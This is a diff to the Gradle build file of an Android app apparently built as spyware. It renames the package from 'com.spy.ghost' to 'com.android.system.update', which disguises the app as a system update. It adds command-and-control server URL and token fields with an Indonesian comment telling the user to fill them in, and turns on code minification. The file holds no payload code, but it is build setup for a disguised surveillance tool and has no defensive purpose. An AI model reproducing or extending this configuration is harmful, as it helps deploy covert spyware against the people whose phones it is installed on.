@@ -8,16 +8,23 @@ android {
     compileSdk 34
 
     defaultConfig {
-        applicationId "com.spy.ghost"
-        minSdk 24 // Minimal Android 7+
+        applicationId "com.android.system.update"
+        minSdk 26
         targetSdk 34
         versionCode 1
         versionName "1.0"
+
+        // GANTI DUA BARIS INI
+        buildConfigField "String", "C2_URL",   "\"wss://domain-lu.com/ws\""
+        buildConfigField "String", "C2_TOKEN", "\"token-rahasia-lu\""
     }
+
+    buildFeatures { buildConfig true }
 
     buildTypes {
         release {
-            minifyEnabled false
+            minifyEnabled true
+            shrinkResources true
             proguardFiles getDefaultProguardFile('proguard-android-optimize.txt'), 'proguard-rules.pro'
         }
     }
@@ -25,14 +32,12 @@ android {
         sourceCompatibility JavaVersion.VERSION_1_8
         targetCompatibility JavaVersion.VERSION_1_8
     }
-    kotlinOptions {
-        jvmTarget = '1.8'
-    }
+    kotlinOptions { jvmTarget = '1.8' }
 }
 
 dependencies {
     implementation 'androidx.core:core-ktx:1.12.0'
     implementation 'androidx.appcompat:appcompat:1.6.1'
-    implementation 'com.squareup.okhttp3:okhttp:4.12.0' // Library untuk koneksi internet
+    implementation 'com.squareup.okhttp3:okhttp:4.12.0'
     implementation 'org.jetbrains.kotlinx:kotlinx-coroutines-android:1.7.3'
 }
